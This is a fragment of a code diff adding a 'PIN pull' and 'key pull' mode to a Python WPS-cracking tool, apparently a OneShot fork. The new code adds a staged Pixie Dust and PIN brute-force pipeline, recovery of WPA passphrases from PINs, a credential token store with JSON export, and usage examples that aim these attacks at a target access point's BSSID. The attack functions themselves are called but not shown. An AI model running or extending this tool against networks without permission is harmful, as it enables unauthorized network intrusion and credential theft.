     --restore-procs          : Restore processes killed by -k/--kill on exit
     -D, --dont-touch-settings: (Android) Do not disable/restore WiFi on start/exit
 
+PIN pull / key pull / token:
+    -P, --pin-pull           : Staged PIN pull: token -> PIN DB -> vendor PIN prediction
+                               -> Pixie Dust (multi-mode) -> null PIN -> PBC
+    --key-pull               : Pull the WPA PSK using a known PIN (-p) or stored token
+    --pixie-mode=<1-5>       : Force one pixiewps mode (1 RT, 2 eCos simple,
+                               3 RTL819x, 4 eCos simplest, 5 eCos Knuth)
+    --no-token               : Disable the credential token store
+    --token-list             : List stored credential tokens and exit
+    --token-export=<file>    : Export credential tokens to JSON and exit
+    --token-import=<file>    : Import credential tokens from JSON
+
 Output files (written automatically on crack success):
     FARHAN-Shot.txt          : Primary credentials file in script directory (fallback: ~/FARHAN-Shot.txt)
     Wifi.txt                 : Legacy credentials file in script directory (fallback: ~/Wifi.txt)
@@ -7680,6 +8090,10 @@ Output files (written automatically on crack success):
     reports/stored.csv       : Same data in CSV format (when -w/--write used)
 
 Example:
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -P             # Full PIN pull on one AP
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -K --pixie-mode 3  # Force pixiewps mode 3
+    %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF --key-pull -p 12345670  # PIN -> PSK
+    %(prog)s --token-list                                 # Show stored credential tokens
     %(prog)s -i wlan0 -K                                  # Pixie Dust on all APs
     %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -K            # Pixie Dust on specific AP
     %(prog)s -i wlan0 -B -d 1                             # Bruteforce with 1s delay
@@ -7816,6 +8230,28 @@ if __name__ == '__main__':
     parser.add_argument('--no-retry',               action='store_true',
                         help='Disable automatic scan retry on failure (single attempt only)')
 
+    # -- PIN pull / key pull / credential token options -------------------------
+    pull_group = parser.add_argument_group(
+        'PIN pull / key pull / token',
+        'Staged PIN recovery, WPA PSK pull and persistent credential tokens'
+    )
+    pull_group.add_argument('-P', '--pin-pull',      action='store_true',
+                            help='PIN pull pipeline: token -> PIN DB -> vendor PIN prediction -> '
+                                 'Pixie Dust (multi-mode) -> null PIN -> PBC')
+    pull_group.add_argument('--key-pull',            action='store_true',
+                            help='Pull the WPA PSK using a known PIN (-p) or stored credential token')
+    pull_group.add_argument('--pixie-mode',          type=int, choices=(1, 2, 3, 4, 5),
+                            default=None, metavar='<1-5>',
+                            help='Force one pixiewps mode instead of trying all modes')
+    pull_group.add_argument('--no-token',            action='store_true',
+                            help='Disable the credential token store (no read / no write)')
+    pull_group.add_argument('--token-list',          action='store_true',
+                            help='List stored credential tokens and exit')
+    pull_group.add_argument('--token-export',        type=str, metavar='<file.json>',
+                            help='Export credential tokens to a JSON file and exit')
+    pull_group.add_argument('--token-import',        type=str, metavar='<file.json>',
+                            help='Import credential tokens from a JSON file')
+
     # -- FireSoft / OneShot credential-masking options --------------------------
     fs_group = parser.add_argument_group(
         'FireSoft / Phone (OneShot)',
@@ -7870,6 +8306,35 @@ if __name__ == '__main__':
         _USE_COLOR = False
         ok = '[+]'; err = '[-]'; ask = '[?]'
         info = '[i]'; warn = '[!]'; p_status = '[P]'
+
+    # -- Credential token store (pin-pull / key-pull cache) ----------------------
+    _token_store = None
+    if not getattr(args, 'no_token', False):
+        try:
+            _token_store = CredentialTokenStore()
+        except Exception as _tse:
+            print(f'{warn} Credential token store unavailable: {_tse}')
+    if getattr(args, 'token_import', None):
+        _imp_store = _token_store or CredentialTokenStore()
+        try:
+            _n_imp = _imp_store.import_from(args.token_import)
+            print(f'{ok} Imported {_n_imp} credential token(s) from {args.token_import}')
+            _token_store = _imp_store
+        except Exception as _tie:
+            print(f'{warn} Token import failed: {_tie}')
+    if getattr(args, 'token_list', False):
+        print(_token_store.format_table() if _token_store else 'credential token store unavailable')
+        sys.exit(0)
+    if getattr(args, 'token_export', None):
+        if _token_store is None:
+            print(f'{err} Credential token store unavailable')
+            sys.exit(1)
+        try:
+            _n_exp = _token_store.export_to(args.token_export)
+            print(f'{ok} Exported {_n_exp} credential token(s) to {args.token_export}')
+        except Exception as _tee:
+            print(f'{warn} Token export failed: {_tee}')
+        sys.exit(0)
 
     # -- Apply FireSoft / OneShot settings from CLI args -------------------------
     # Auto-detect OS target when not explicitly set
@@ -8008,6 +8473,8 @@ if __name__ == '__main__':
         'recurring_delay':  _recurring_delay_parsed,
         'vuln_list_file':   args.vuln_list,
         'save_ap':          getattr(args, 'save_ap', False),
+        'token_store':      _token_store,
+        'pixie_mode':       getattr(args, 'pixie_mode', None),
     }
 
     # -- --show-rfkill: display RF-Kill status and exit ---------------------------
@@ -8159,6 +8626,16 @@ if __name__ == '__main__':
                         else:
                             args.bssid = None
                             continue
+
+                    # -- PIN pull pipeline (-P / --pin-pull) -----------------------
+                    elif getattr(args, 'pin_pull', False):
+                        _pin_pull_attack(companion, args.bssid,
+                                         getattr(args, 'ssid', '') or '', args)
+
+                    # -- Key pull (--key-pull): known PIN or token -> WPA PSK ------
+                    elif getattr(args, 'key_pull', False):
+                        _key_pull_attack(companion, args.bssid,
+                                         getattr(args, 'ssid', '') or '', args)
 
                     # -- Auto mode: confidence-ordered full attack pipeline --------
                     elif getattr(args, 'auto', False):
